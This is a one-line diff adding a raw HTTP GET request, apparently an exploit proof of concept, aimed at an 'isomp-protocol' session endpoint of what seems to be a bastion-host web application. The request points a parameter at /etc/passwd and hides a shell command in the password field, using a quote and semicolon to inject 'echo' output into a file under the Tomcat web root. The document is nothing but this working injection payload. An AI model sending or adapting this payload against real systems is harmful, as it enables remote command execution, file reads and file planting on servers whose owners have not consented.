@@ -1,0 +1,1 @@
+GET /isomp-protocol/protocol/session?keyPath=/etc/passwd&protocol=ssh&keypassword=123456%27%3Becho+fd827c76d2+%3E%20/usr/local/tomcat/webapps/fort/trust/version/randomstr.txt;&sshd=1 HTTP/1.1
